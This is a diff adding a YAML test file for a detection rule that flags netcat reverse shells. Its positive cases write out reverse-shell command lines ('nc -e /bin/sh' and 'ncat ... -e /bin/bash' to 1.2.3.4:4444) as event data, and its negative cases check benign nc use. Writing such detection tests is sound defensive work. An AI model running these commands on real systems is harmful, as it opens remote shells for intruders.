@@ -1,0 +1,22 @@
+rule_id: SIGMA-REVSHELL-001
+cases:
+  - name: nc -e fires
+    events:
+      - {event_type: process_start, host: h1, process: {name: nc, cmdline: [nc, -e, /bin/sh, 1.2.3.4, 4444]}}
+    expect: match
+  - name: ncat -e fires
+    events:
+      - {event_type: process_start, host: h1, process: {name: ncat, cmdline: [ncat, 1.2.3.4, 4444, -e, /bin/bash]}}
+    expect: match
+  - name: nc without -e does not fire
+    events:
+      - {event_type: process_start, host: h1, process: {name: nc, cmdline: [nc, -l, 1234]}}
+    expect: no_match
+  - name: filter excludes --exec-help usage
+    events:
+      - {event_type: process_start, host: h1, process: {name: nc, cmdline: [nc, --exec-help]}}
+    expect: no_match
+  - name: unrelated process never fires
+    events:
+      - {event_type: process_start, host: h1, process: {name: bash, cmdline: [bash, -c, ls]}}
+    expect: no_match
